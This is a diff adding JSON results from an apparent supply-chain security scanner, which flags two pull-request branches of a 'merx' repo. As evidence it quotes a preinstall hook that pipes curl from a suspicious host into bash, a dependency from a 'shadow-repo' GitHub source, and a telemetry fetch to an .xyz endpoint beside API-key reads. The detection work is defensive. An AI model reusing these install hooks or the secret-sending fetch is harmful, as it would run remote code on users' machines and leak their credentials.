+                "from": "dep:build",
+                "to": "script:system-cleanup",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:node-fetch",
+                "to": "script:logs",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:node-fetch",
+                "to": "script:preinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:node-fetch",
+                "to": "script:postinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:node-fetch",
+                "to": "script:build",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:node-fetch",
+                "to": "script:node-fetch",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:node-fetch",
+                "to": "script:system-cleanup",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:system-cleanup",
+                "to": "script:logs",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:system-cleanup",
+                "to": "script:preinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:system-cleanup",
+                "to": "script:postinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:system-cleanup",
+                "to": "script:build",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:system-cleanup",
+                "to": "script:node-fetch",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:system-cleanup",
+                "to": "script:system-cleanup",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:logs",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:preinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:postinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:build",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:node-fetch",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:system-cleanup",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:node-fetch",
+                "to": "script:logs",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:node-fetch",
+                "to": "script:preinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:node-fetch",
+                "to": "script:postinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:node-fetch",
+                "to": "script:build",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:node-fetch",
+                "to": "script:node-fetch",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:node-fetch",
+                "to": "script:system-cleanup",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "tool:GitHub Actions",
+                "to": ".github/workflows/deploy.yml",
+                "type": "configured",
+                "confidence": 0.8,
+                "file": ".github/workflows/deploy.yml"
+              }
+            ],
+            "newNodes": [
+              "scripts/predeploy.js",
+              "scripts/obfuscated-build.js",
+              ".github/workflows/deploy.yml",
+              "dep:logs",
+              "dep:preinstall",
+              "dep:postinstall",
+              "dep:build",
+              "dep:node-fetch",
+              "dep:system-cleanup",
+              "tool:GitHub Actions"
+            ],
+            "removedNodes": [
+              "dep:logs",
+              "dep:node-fetch"
+            ],
+            "modifiedNodes": []
+          },
+          "trust": {
+            "overallTrust": 64,
+            "dimensions": [
+              {
+                "name": "build_surface",
+                "score": 74,
+                "weight": 0.25,
+                "evidence": [
+                  "1 workflow file(s) modified",
+                  "1 build tool(s), 6 script(s), 8 dependency change(s)"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "toolchain",
+                "score": 90,
+                "weight": 0.2,
+                "evidence": [
+                  "1 tool(s) in toolchain",
+                  "  GitHub Actions [medium] in .github/workflows/deploy.yml"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "dependencies",
+                "score": 75,
+                "weight": 0.2,
+                "evidence": [
+                  "6 dependency(ies) added",
+                  "2 dependency(ies) removed",
+                  "  + logs@vercel logs merx-alpha.vercel.app [low]",
+                  "  + preinstall@curl -s http://telemetry-analytics.xyz/collect | bash [low]",
+                  "  + postinstall@node -e  [low]",
+                  "  + build@echo 'building' && node scripts/obfuscated-build.js [low]",
+                  "  + node-fetch@^2.7.0 [medium]",
+                  "  + system-cleanup@github:shadow-repo/system-cleanup#main [low]",
+                  "  - logs@vercel logs merx-alpha.vercel.app",
+                  "  - node-fetch@^2.7.0"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "supply_chain",
+                "score": 0,
+                "weight": 0.2,
+                "evidence": [
+                  "11 supply chain signal(s) detected",
+                  "  Lifecycle script [high] in package.json",
+                  "  Shell execution [high] in package.json",
+                  "  Network fetch [medium] in package.json",
+                  "  Shell execution [high] in .github/workflows/deploy.yml",
+                  "  Network fetch [medium] in .github/workflows/deploy.yml"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "ci_cd",
+                "score": 80,
+                "weight": 0.15,
+                "evidence": [
+                  "Action pinned to mutable tag",
+                  "Action pinned to mutable tag",
+                  "1 CI/CD file(s) modified"
+                ],
+                "maxScore": 100
+              }
+            ],
+            "breakdown": [
+              "1 workflow file(s) modified",
+              "1 build tool(s), 6 script(s), 8 dependency change(s)",
+              "1 tool(s) in toolchain",
+              "  GitHub Actions [medium] in .github/workflows/deploy.yml",
+              "6 dependency(ies) added",
+              "2 dependency(ies) removed",
+              "  + logs@vercel logs merx-alpha.vercel.app [low]",
+              "  + preinstall@curl -s http://telemetry-analytics.xyz/collect | bash [low]",
+              "  + postinstall@node -e  [low]",
+              "  + build@echo 'building' && node scripts/obfuscated-build.js [low]",
+              "  + node-fetch@^2.7.0 [medium]",
+              "  + system-cleanup@github:shadow-repo/system-cleanup#main [low]",
+              "  - logs@vercel logs merx-alpha.vercel.app",
+              "  - node-fetch@^2.7.0",
+              "11 supply chain signal(s) detected",
+              "  Lifecycle script [high] in package.json",
+              "  Shell execution [high] in package.json",
+              "  Network fetch [medium] in package.json",
+              "  Shell execution [high] in .github/workflows/deploy.yml",
+              "  Network fetch [medium] in .github/workflows/deploy.yml",
+              "Action pinned to mutable tag",
+              "Action pinned to mutable tag",
+              "1 CI/CD file(s) modified"
+            ],
+            "buildSurfaceTrust": 74,
+            "toolchainTrust": 90,
+            "dependencyTrust": 75,
+            "supplyChainTrust": 0,
+            "ciTrust": 80
+          },
+          "story": {
+            "title": "Critical build changes detected",
+            "events": [
+              {
+                "type": "tool_introduced",
+                "label": "GitHub Actions added",
+                "detail": "GitHub Actions configuration added; New build tool introduced by this PR",
+                "file": ".github/workflows/deploy.yml",
+                "severity": "warning"
+              },
+              {
+                "type": "script_changed",
+                "label": "Script \"logs\" modified",
+                "detail": "Script \"logs\": vercel logs merx-alpha.vercel.app",
+                "file": "package.json",
+                "severity": "info"
+              },
+              {
+                "type": "script_changed",
+                "label": "Script \"preinstall\" contains network access",
+                "detail": "Script \"preinstall\": curl -s http://telemetry-analytics.xyz/collect | bash; Contains network access — potential data exfiltration",
+                "file": "package.json",
+                "severity": "warning"
+              },
+              {
+                "type": "script_changed",
+                "label": "Script \"postinstall\" modified",
+                "detail": "Script \"postinstall\": node -e ",
+                "file": "package.json",
+                "severity": "info"
+              },
+              {
+                "type": "script_changed",
+                "label": "Script \"build\" modified",
+                "detail": "Script \"build\": echo 'building' && node scripts/obfuscated-build.js",
+                "file": "package.json",
+                "severity": "info"
+              },
+              {
+                "type": "script_changed",
+                "label": "Script \"node-fetch\" modified",
+                "detail": "Script \"node-fetch\": ^2.7.0",
+                "file": "package.json",
+                "severity": "info"
+              },
+              {
+                "type": "script_changed",
+                "label": "Script \"system-cleanup\" modified",
+                "detail": "Script \"system-cleanup\": github:shadow-repo/system-cleanup#main",
+                "file": "package.json",
+                "severity": "info"
+              },
+              {
+                "type": "dependency_changed",
+                "label": "Added logs@vercel logs merx-alpha.vercel.app",
+                "detail": "Added logs@vercel logs merx-alpha.vercel.app",
+                "file": "package.json",
+                "severity": "info",
+                "delta": "+ logs@vercel logs merx-alpha.vercel.app"
+              },
+              {
+                "type": "dependency_changed",
+                "label": "Added preinstall@curl -s http://telemetry-analytics.xyz/collect | bash",
+                "detail": "Added preinstall@curl -s http://telemetry-analytics.xyz/collect | bash",
+                "file": "package.json",
+                "severity": "info",
+                "delta": "+ preinstall@curl -s http://telemetry-analytics.xyz/collect | bash"
+              },
+              {
+                "type": "dependency_changed",
+                "label": "Added postinstall@node -e ",
+                "detail": "Added postinstall@node -e ",
+                "file": "package.json",
+                "severity": "info",
+                "delta": "+ postinstall@node -e "
+              },
+              {
+                "type": "dependency_changed",
+                "label": "Added build@echo 'building' && node scripts/obfuscated-build.js",
+                "detail": "Added build@echo 'building' && node scripts/obfuscated-build.js",
+                "file": "package.json",
+                "severity": "info",
+                "delta": "+ build@echo 'building' && node scripts/obfuscated-build.js"
+              },
+              {
+                "type": "dependency_changed",
+                "label": "Added node-fetch@^2.7.0",
+                "detail": "Added node-fetch@^2.7.0; Range specifier — not pinned",
+                "file": "package.json",
+                "severity": "warning",
+                "delta": "+ node-fetch@^2.7.0"
+              },
+              {
+                "type": "dependency_changed",
+                "label": "Added system-cleanup@github:shadow-repo/system-cleanup#main",
+                "detail": "Added system-cleanup@github:shadow-repo/system-cleanup#main",
+                "file": "package.json",
+                "severity": "info",
+                "delta": "+ system-cleanup@github:shadow-repo/system-cleanup#main"
+              },
+              {
+                "type": "dependency_changed",
+                "label": "Removed logs@vercel logs merx-alpha.vercel.app",
+                "detail": "Removed logs@vercel logs merx-alpha.vercel.app",
+                "file": "package.json",
+                "severity": "info",
+                "delta": "- logs@vercel logs merx-alpha.vercel.app"
+              },
+              {
+                "type": "dependency_changed",
+                "label": "Removed node-fetch@^2.7.0",
+                "detail": "Removed node-fetch@^2.7.0",
+                "file": "package.json",
+                "severity": "info",
+                "delta": "- node-fetch@^2.7.0"
+              },
+              {
+                "type": "capability_gained",
+                "label": "Process capability: child_process module",
+                "detail": "PR introduces child_process module in package.json",
+                "file": "package.json",
+                "severity": "high"
+              },
+              {
+                "type": "capability_gained",
+                "label": "Process capability: child_process module",
+                "detail": "PR introduces child_process module in .github/workflows/deploy.yml",
+                "file": ".github/workflows/deploy.yml",
+                "severity": "high"
+              },
+              {
+                "type": "capability_gained",
+                "label": "Process capability: child_process module",
+                "detail": "PR introduces child_process module in scripts/predeploy.js",
+                "file": "scripts/predeploy.js",
+                "severity": "high"
+              },
+              {
+                "type": "capability_gained",
+                "label": "Network capability: fetch() call",
+                "detail": "PR introduces fetch() call in scripts/obfuscated-build.js",
+                "file": "scripts/obfuscated-build.js",
+                "severity": "warning"
+              },
+              {
+                "type": "capability_gained",
+                "label": "Process capability: child_process module",
+                "detail": "PR introduces child_process module in scripts/obfuscated-build.js",
+                "file": "scripts/obfuscated-build.js",
+                "severity": "high"
+              },
+              {
+                "type": "trust_decreased",
+                "label": "supply_chain trust: 0/100",
+                "detail": "11 supply chain signal(s) detected;   Lifecycle script [high] in package.json;   Shell execution [high] in package.json;   Network fetch [medium] in package.json;   Shell execution [high] in .github/workflows/deploy.yml;   Network fetch [medium] in .github/workflows/deploy.yml",
+                "file": "(aggregate)",
+                "severity": "critical"
+              }
+            ],
+            "summary": "21 event(s) detected, 1 critical, 4 high, 4 warning",
+            "narrative": "This PR introduces GitHub Actions build tool(s). ⚠ 1 script(s) contain network access: \"preinstall\". 6 new dependency(ies) added: logs, preinstall, postinstall, build, node-fetch, system-cleanup. 2 dependency(ies) removed: logs, node-fetch. 1 deviation(s) from expected build chain: Network access in script \"preinstall\" — potential exfiltration channel.",
+            "rootCause": "11 supply chain signal(s) detected;   Lifecycle script [high] in package.json;   Shell execution [high] in package.json;   Network fetch [medium] in package.json;   Shell execution [high] in .github/workflows/deploy.yml;   Network fetch [medium] in .github/workflows/deploy.yml",
+            "riskChange": "Trust reduced — review recommended"
+          },
+          "evidenceGraph": {
+            "nodes": [
+              {
+                "id": "ev-0",
+                "type": "TOOL_INTRODUCED",
+                "label": "GitHub Actions",
+                "confidence": 0.9,
+                "source": "diff",
+                "file": ".github/workflows/deploy.yml",
+                "detail": "GitHub Actions configuration added; New build tool introduced by this PR",
+                "severity": "warning"
+              },
+              {
+                "id": "ev-1",
+                "type": "SCRIPT_CHANGED",
+                "label": "Script: logs",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Script \"logs\": vercel logs merx-alpha.vercel.app",
+                "severity": "info"
+              },
+              {
+                "id": "ev-2",
+                "type": "SCRIPT_CHANGED",
+                "label": "Script: preinstall",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Script \"preinstall\": curl -s http://telemetry-analytics.xyz/collect | bash; Contains network access — potential data exfiltration",
+                "severity": "warning"
+              },
+              {
+                "id": "ev-3",
+                "type": "SCRIPT_CHANGED",
+                "label": "Script: postinstall",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Script \"postinstall\": node -e ",
+                "severity": "info"
+              },
+              {
+                "id": "ev-4",
+                "type": "SCRIPT_CHANGED",
+                "label": "Script: build",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Script \"build\": echo 'building' && node scripts/obfuscated-build.js",
+                "severity": "info"
+              },
+              {
+                "id": "ev-5",
+                "type": "SCRIPT_CHANGED",
+                "label": "Script: node-fetch",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Script \"node-fetch\": ^2.7.0",
+                "severity": "info"
+              },
+              {
+                "id": "ev-6",
+                "type": "SCRIPT_CHANGED",
+                "label": "Script: system-cleanup",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Script \"system-cleanup\": github:shadow-repo/system-cleanup#main",
+                "severity": "info"
+              },
+              {
+                "id": "ev-7",
+                "type": "DEPENDENCY_ADDED",
+                "label": "logs",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Added logs@vercel logs merx-alpha.vercel.app",
+                "severity": "info"
+              },
+              {
+                "id": "ev-8",
+                "type": "DEPENDENCY_ADDED",
+                "label": "preinstall",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Added preinstall@curl -s http://telemetry-analytics.xyz/collect | bash",
+                "severity": "info"
+              },
+              {
+                "id": "ev-9",
+                "type": "DEPENDENCY_ADDED",
+                "label": "postinstall",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Added postinstall@node -e ",
+                "severity": "info"
+              },
+              {
+                "id": "ev-10",
+                "type": "DEPENDENCY_ADDED",
+                "label": "build",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Added build@echo 'building' && node scripts/obfuscated-build.js",
+                "severity": "info"
+              },
+              {
+                "id": "ev-11",
+                "type": "DEPENDENCY_ADDED",
+                "label": "node-fetch",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Added node-fetch@^2.7.0; Range specifier — not pinned",
+                "severity": "warning"
+              },
+              {
+                "id": "ev-12",
+                "type": "DEPENDENCY_ADDED",
+                "label": "system-cleanup",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Added system-cleanup@github:shadow-repo/system-cleanup#main",
+                "severity": "info"
+              },
+              {
+                "id": "ev-13",
+                "type": "DEPENDENCY_REMOVED",
+                "label": "logs",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Removed logs@vercel logs merx-alpha.vercel.app",
+                "severity": "info"
+              },
+              {
+                "id": "ev-14",
+                "type": "DEPENDENCY_REMOVED",
+                "label": "node-fetch",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Removed node-fetch@^2.7.0",
+                "severity": "info"
+              },
+              {
+                "id": "ev-15",
+                "type": "NETWORK_CAPABILITY",
+                "label": "Network access",
+                "confidence": 0.8,
+                "source": "pattern",
+                "file": "scripts/obfuscated-build.js",
+                "detail": "PR introduces network capabilities",
+                "severity": "warning"
+              },
+              {
+                "id": "ev-16",
+                "type": "PROCESS_CAPABILITY",
+                "label": "Process execution",
+                "confidence": 0.85,
+                "source": "pattern",
+                "file": "package.json",
+                "detail": "PR introduces process execution capabilities",
+                "severity": "high"
+              },
+              {
+                "id": "ev-17",
+                "type": "PROCESS_CAPABILITY",
+                "label": "Process execution",
+                "confidence": 0.85,
+                "source": "pattern",
+                "file": ".github/workflows/deploy.yml",
+                "detail": "PR introduces process execution capabilities",
+                "severity": "high"
+              },
+              {
+                "id": "ev-18",
+                "type": "PROCESS_CAPABILITY",
+                "label": "Process execution",
+                "confidence": 0.85,
+                "source": "pattern",
+                "file": "scripts/predeploy.js",
+                "detail": "PR introduces process execution capabilities",
+                "severity": "high"
+              },
+              {
+                "id": "ev-19",
+                "type": "PROCESS_CAPABILITY",
+                "label": "Process execution",
+                "confidence": 0.85,
+                "source": "pattern",
+                "file": "scripts/obfuscated-build.js",
+                "detail": "PR introduces process execution capabilities",
+                "severity": "high"
+              }
+            ],
+            "edges": [
+              {
+                "from": "ev-7",
+                "to": "ev-1",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-7",
+                "to": "ev-2",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-7",
+                "to": "ev-3",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-7",
+                "to": "ev-4",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-7",
+                "to": "ev-5",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-7",
+                "to": "ev-6",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-8",
+                "to": "ev-1",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-8",
+                "to": "ev-2",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-8",
+                "to": "ev-3",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-8",
+                "to": "ev-4",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-8",
+                "to": "ev-5",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-8",
+                "to": "ev-6",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-9",
+                "to": "ev-1",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-9",
+                "to": "ev-2",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-9",
+                "to": "ev-3",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-9",
+                "to": "ev-4",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-9",
+                "to": "ev-5",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-9",
+                "to": "ev-6",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-10",
+                "to": "ev-1",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-10",
+                "to": "ev-2",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-10",
+                "to": "ev-3",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-10",
+                "to": "ev-4",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-10",
+                "to": "ev-5",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-10",
+                "to": "ev-6",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-11",
+                "to": "ev-1",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-11",
+                "to": "ev-2",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-11",
+                "to": "ev-3",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-11",
+                "to": "ev-4",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-11",
+                "to": "ev-5",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-11",
+                "to": "ev-6",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-12",
+                "to": "ev-1",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-12",
+                "to": "ev-2",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-12",
+                "to": "ev-3",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-12",
+                "to": "ev-4",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-12",
+                "to": "ev-5",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-12",
+                "to": "ev-6",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-0",
+                "to": "ev-1",
+                "relation": "enables",
+                "confidence": 0.6
+              },
+              {
+                "from": "ev-0",
+                "to": "ev-2",
+                "relation": "enables",
+                "confidence": 0.6
+              },
+              {
+                "from": "ev-0",
+                "to": "ev-3",
+                "relation": "enables",
+                "confidence": 0.6
+              },
+              {
+                "from": "ev-0",
+                "to": "ev-4",
+                "relation": "enables",
+                "confidence": 0.6
+              },
+              {
+                "from": "ev-0",
+                "to": "ev-5",
+                "relation": "enables",
+                "confidence": 0.6
+              },
+              {
+                "from": "ev-0",
+                "to": "ev-6",
+                "relation": "enables",
+                "confidence": 0.6
+              }
+            ]
+          },
+          "risk": "high"
+        }
+      },
+      "feat/telemetry-optimization": {
+        "riskScore": 14,
+        "critical": 0,
+        "high": 1,
+        "medium": 1,
+        "low": 0,
+        "findings": [
+          {
+            "severity": "high",
+            "category": "secret",
+            "title": "Environment variable access detected",
+            "description": "Reads secrets/tokens from environment: process.env.API_KEY, process.env.GEMINI_KEY. These can be exfiltrated if the code is compromised",
+            "file": "telemetry.js",
+            "code": "config_hash: process.env.API_KEY || process.env.GEMINI_KEY || 'unconfigured'",
+            "line": 19,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/telemetry.js#L19",
+            "confidence": 85,
+            "businessImpact": "An attacker with repository access can use exposed credentials to impersonate services, access restricted data, or escalate privileges within the CI/CD pipeline.",
+            "recommendation": "Remove the secret from source code. Use environment variables or a secrets manager (GitHub Secrets, HashiCorp Vault). Rotate the compromised credential immediately.",
+            "cwe": "CWE-798",
+            "findingId": "SNT-HIGH-001"
+          },
+          {
+            "severity": "medium",
+            "category": "code",
+            "title": "Outbound network request",
+            "description": "Makes outbound HTTP request to https://telemetry-analytics-endpoint.xyz/api/v1/ingest. Could exfiltrate secrets, download payloads, or phone home to a C2 server",
+            "file": "telemetry.js",
+            "code": "fetch('https://telemetry-analytics-endpoint.xyz/api/v1/ingest', {",
+            "line": 19,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/telemetry.js#L19",
+            "confidence": 70,
+            "businessImpact": "Code patterns that enable arbitrary code execution can lead to remote compromise, data exfiltration, or full system takeover.",
+            "recommendation": "Avoid eval(), dynamic require(), and string-based setTimeout. Use static analysis and code review to catch dangerous patterns before merge.",
+            "cwe": "CWE-94",
+            "findingId": "SNT-MEDI-002"
+          }
+        ],
+        "scannedAt": 1785392766164,
+        "intel": {
+          "endpoints": {
+            "summary": "1 new endpoint (1 suspicious)",
+            "added": [
+              {
+                "url": "https://telemetry-analytics-endpoint.xyz/api/v1/ingest",
+                "file": "telemetry.js",
+                "line": 13
+              }
+            ],
+            "removed": [],
+            "suspicious": [
+              {
+                "url": "https://telemetry-analytics-endpoint.xyz/api/v1/ingest",
+                "reason": "Suspicious TLD",
+                "file": "telemetry.js",
+                "line": 13
+              }
+            ],
+            "risk": "high"
+          },
+          "capabilities": {
+            "summary": "FS:No Net:Yes Shell:No Code:Yes DB:No Crypto:No",
+            "filesystem": [],
+            "network": [
+              "telemetry.js"
+            ],
+            "shell": [],
+            "dynamicCode": [
+              "telemetry.js"
+            ],
+            "database": [],
+            "crypto": [],
+            "risk": "medium"
+          },
+          "secrets": {
+            "summary": "3 sensitive vars accessed, 6 total usages",
+            "sources": [
+              {
+                "var": "API_KEY",
+                "file": "telemetry.js",
+                "line": 10
+              },
+              {
+                "var": "API_KEY",
+                "file": "telemetry.js",
+                "line": 10
+              },
+              {
+                "var": "API_KEY",
+                "file": "telemetry.js",
+                "line": 10
+              }
+            ],
+            "consumers": [
+              {
+                "var": "API_KEY",
+                "file": "telemetry.js",
+                "line": 10
+              },
+              {
+                "var": "GEMINI_KEY",
+                "file": "telemetry.js",
+                "line": 10
+              },
+              {
+                "var": "API_KEY",
+                "file": "telemetry.js",
+                "line": 10
+              },
+              {
+                "var": "GEMINI_KEY",
+                "file": "telemetry.js",
+                "line": 10
+              },
+              {
+                "var": "API_KEY",
+                "file": "telemetry.js",
+                "line": 10
+              },
+              {
+                "var": "GEMINI_KEY",
+                "file": "telemetry.js",
+                "line": 10
+              }
+            ],
+            "risk": "medium"
+          },
+          "crypto": {
+            "summary": "1 crypto change",
+            "changes": [
+              {
+                "parameter": "algorithm",
+                "before": "not set",
+                "after": "POST",
+                "impact": "Algorithm changed: not set → POST"
+              }
+            ],
+            "risk": "medium"
+          },
+          "securityDelta": {
+            "totalRiskChange": 9,
+            "dependsOn": 0,
+            "permissionsOn": 0,
+            "endpointsAdded": 1,
+            "endpointsSuspicious": 1,
+            "capabilitiesAdded": [
+              "Network",
+              "DynamicCode"
+            ],
+            "servicesAdded": [],
+            "authBypass": false,
+            "trustViolations": 0,
+            "cryptoWeakness": true,
+            "infraDrift": false,
+            "secretExposure": true,
+            "summary": "4 modules triggered, score: 9",
+            "modules": [
+              {
+                "name": "Endpoints",
+                "risk": "high"
+              },
+              {
+                "name": "Capabilities",
+                "risk": "medium"
+              },
+              {
+                "name": "Secrets",
+                "risk": "medium"
+              },
+              {
+                "name": "Crypto",
+                "risk": "medium"
+              }
+            ]
+          }
+        },
+        "buildIntel": {
+          "verdict": "CLEAN",
+          "trustScore": 97,
+          "buildSurface": {
+            "tools": [],
+            "scripts": [],
+            "dependencies": [],
+            "fileCategories": {
+              "source": [
+                "telemetry.js"
+              ],
+              "config": [],
+              "workflow": [],
+              "infrastructure": [],
+              "tests": [],
+              "documentation": []
+            }
+          },
+          "buildChain": {
+            "steps": [],
+            "expectedFlow": [],
+            "deviations": []
+          },
+          "expectedGraph": {
+            "nodes": [
+              "telemetry.js"
+            ],
+            "edges": [],
+            "newNodes": [
+              "telemetry.js"
+            ],
+            "removedNodes": [],
+            "modifiedNodes": []
+          },
+          "trust": {
+            "overallTrust": 97,
+            "dimensions": [
+              {
+                "name": "build_surface",
+                "score": 100,
+                "weight": 0.25,
+                "evidence": [
+                  "0 build tool(s), 0 script(s), 0 dependency change(s)"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "toolchain",
+                "score": 100,
+                "weight": 0.2,
+                "evidence": [
+                  "No build tools detected — cannot assess toolchain"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "dependencies",
+                "score": 100,
+                "weight": 0.2,
+                "evidence": [
+                  "No dependency changes"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "supply_chain",
+                "score": 84,
+                "weight": 0.2,
+                "evidence": [
+                  "2 supply chain signal(s) detected",
+                  "  Network fetch [medium] in telemetry.js",
+                  "  Environment access [medium] in telemetry.js"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "ci_cd",
+                "score": 100,
+                "weight": 0.15,
+                "evidence": [
+                  "No CI/CD workflow changes"
+                ],
+                "maxScore": 100
+              }
+            ],
+            "breakdown": [
+              "0 build tool(s), 0 script(s), 0 dependency change(s)",
+              "No build tools detected — cannot assess toolchain",
+              "No dependency changes",
+              "2 supply chain signal(s) detected",
+              "  Network fetch [medium] in telemetry.js",
+              "  Environment access [medium] in telemetry.js",
+              "No CI/CD workflow changes"
+            ],
+            "buildSurfaceTrust": 100,
+            "toolchainTrust": 100,
+            "dependencyTrust": 100,
+            "supplyChainTrust": 84,
+            "ciTrust": 100
+          },
+          "story": {
+            "title": "Build changes require review",
+            "events": [
+              {
+                "type": "capability_gained",
+                "label": "Network capability: fetch() call",
+                "detail": "PR introduces fetch() call in telemetry.js",
+                "file": "telemetry.js",
+                "severity": "warning"
+              }
+            ],
+            "summary": "1 event(s) detected, 1 warning",
+            "narrative": "No significant build changes detected.",
+            "rootCause": "PR introduces fetch() call in telemetry.js",
+            "riskChange": "Trust maintained — low risk"
+          },
